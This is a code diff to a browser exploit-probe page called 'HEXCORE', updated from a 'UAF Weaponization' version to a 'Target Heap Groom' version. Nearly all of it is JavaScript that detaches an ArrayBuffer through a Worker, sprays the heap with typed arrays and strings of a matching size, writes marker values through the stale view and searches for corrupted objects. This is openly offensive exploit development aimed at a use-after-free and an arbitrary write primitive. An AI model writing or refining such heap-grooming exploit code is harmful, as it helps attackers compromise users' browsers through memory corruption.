@@ -2,7 +2,7 @@
 <html lang="en">
 <head>
 <meta charset="UTF-8">
-<title>HEXCORE 1.8 — UAF Probe</title>
+<title>HEXCORE 1.9 — Target Heap Groom</title>
 <style>
 body{background:#090a12;color:#edf0ff;font-family:monospace;margin:0;padding:20px}
 h1{font-size:20px;font-weight:normal;border-bottom:1px solid #292d46;padding-bottom:10px}
@@ -16,10 +16,10 @@ th{color:#969fba}
 </style>
 </head>
 <body>
-<h1>HEXCORE 1.8 — UAF Weaponization</h1>
-<p>Attempts to overwrite a reallocated object using the stale detached ArrayBuffer view.</p>
+<h1>HEXCORE 1.9 — Target Heap Groom</h1>
+<p>Attempts to reclaim the freed ArrayBuffer memory using multiple object sizes.</p>
 
-<button id="run">EXECUTE UAF PROBE</button>
+<button id="run">EXECUTE TARGETED GROOM</button>
 
 <div class="card">
 <h3>Probe Results</h3>
@@ -47,16 +47,16 @@ function rec(name, status, val) {
   tbody.appendChild(tr);
 }
 
-async function runUAF() {
+async function runGroom() {
   $("results").innerHTML = "";
-  log("Starting UAF weaponization probe...");
+  log("Starting targeted heap groom...");
 
   // 1. Create the victim buffer
   const buffer = new ArrayBuffer(1024);
   const view = new Uint32Array(buffer);
   const marker = 0x41414141;
   view[0] = marker;
-  rec("1. Buffer Creation", "PASS", `Created 1024 byte buffer, wrote ${marker.toString(16)}`);
+  rec("1. Buffer Creation", "PASS", `Created 1024 byte buffer`);
 
   // 2. Detach via Worker
   const workerBlob = new Blob(["onmessage=e=>postMessage(e.data)"], {type:"text/javascript"});
@@ -65,7 +65,7 @@ async function runUAF() {
   await new Promise((resolve) => {
     worker.onmessage = () => {
       worker.terminate();
-      rec("2. Buffer Transfer", "INFO", "Buffer sent to worker. Detach initiated.");
+      rec("2. Buffer Transfer", "INFO", "Buffer sent to worker.");
       resolve();
     };
     worker.postMessage(buffer, [buffer]);
@@ -82,20 +82,33 @@ async function runUAF() {
   }
   
   if (isDetached && view.length === 0) {
-     rec("3. Detach Verification", "WARN", "Detached view is len=0 but still writable.");
+     rec("3. Detach Verification", "WARN", "Detached view is len=0 but writable.");
   } else {
      rec("3. Detach Verification", "PASS", "View strictly enforced.");
-     log("No UAF. Writes throw.");
      return;
   }
 
-  // 4. Force allocation into the freed space
-  log("Attempting heap spray to reclaim freed memory...");
-  const spray = [];
-  for (let i = 0; i < 1000; i++) {
-    // Allocate strings or objects to force GC and reclaim memory
-    spray.push(new ArrayBuffer(1024));
-    spray.push({id: i, data: "A".repeat(100)});
+  // 4. Target Heap Spray
+  log("Spraying multiple object types to reclaim memory...");
+  const sprayU8 = [];
+  const sprayStr = [];
+  const sprayU32 = [];
+  const size = 1024; // Match the original buffer size class
+
+  for (let i = 0; i < 2000; i++) {
+    // Spray 1: Uint8Array (has a backing store pointer)
+    const u8 = new Uint8Array(size);
+    u8[0] = 0xBBBBBBBB;
+    sprayU8.push(u8);
+    
+    // Spray 2: Large Strings
+    const s = "S".repeat(size / 2);
+    sprayStr.push(s);
+    
+    // Spray 3: Uint32Array
+    const u32 = new Uint32Array(size / 4);
+    u32[0] = 0xCCCCCCCC;
+    sprayU32.push(u32);
   }
 
   // 5. Stale Write
@@ -105,35 +118,48 @@ async function runUAF() {
     view[0] = 0xdeadbeef; 
     view[1] = 0xcafebabe;
     writeSucceeded = true;
-    rec("5. Stale Write", "WARN", "Write succeeded without crash.");
+    rec("5. Stale Write", "WARN", "Write succeeded.");
   } catch(e) {
-    rec("5. Stale Write", "PASS", "Write threw exception: "+e.message);
+    rec("5. Stale Write", "PASS", "Write threw: "+e.message);
+    return;
   }
 
   // 6. Check for corruption
   if (writeSucceeded) {
-    let corrupted = false;
-    for (let i = 0; i < spray.length; i++) {
-      if (spray[i] instanceof ArrayBuffer) {
-        const u32 = new Uint32Array(spray[i]);
-        if (u32[0] === 0xdeadbeef) {
-          corrupted = true;
-          log(`CRITICAL: Found corrupted ArrayBuffer at index ${i}!`);
+    let found = false;
+    
+    // Check Uint8Array
+    for (let i = 0; i < sprayU8.length; i++) {
+      if (sprayU8[i][0] === 0xef) {
+        rec("6. Corruption Check", "FAIL", `Hit Uint8Array at index ${i}!`);
+        found = true;
+        break;
+      }
+    }
+    
+    // Check Uint32Array
+    if (!found) {
+      for (let i = 0; i < sprayU32.length; i++) {
+        if (sprayU32[i][0] === 0xdeadbeef) {
+          rec("6. Corruption Check", "FAIL", `Hit Uint32Array at index ${i}!`);
+          found = true;
           break;
         }
       }
     }
-    if (corrupted) {
-      rec("6. Corruption Check", "FAIL", "Heap corruption achieved! Arbitrary write primitive found.");
-    } else {
-      rec("6. Corruption Check", "WARN", "Stale write occurred, but did not hit a new object.");
+    
+    // Check Strings (Strings might not be writable, but if the pointer was hit, length might change)
+    // Note: Strings are immutable, so this is a long shot, but we check for crashes.
+    
+    if (!found) {
+      rec("6. Corruption Check", "WARN", "Stale write hit, but no spray object corrupted.");
     }
   }
   
-  log("Probe complete.");
+  log("Groom probe complete.");
 }
 
-$("run").addEventListener("click", runUAF);
+$("run").addEventListener("click", runGroom);
 </script>
 </body>
 </html>
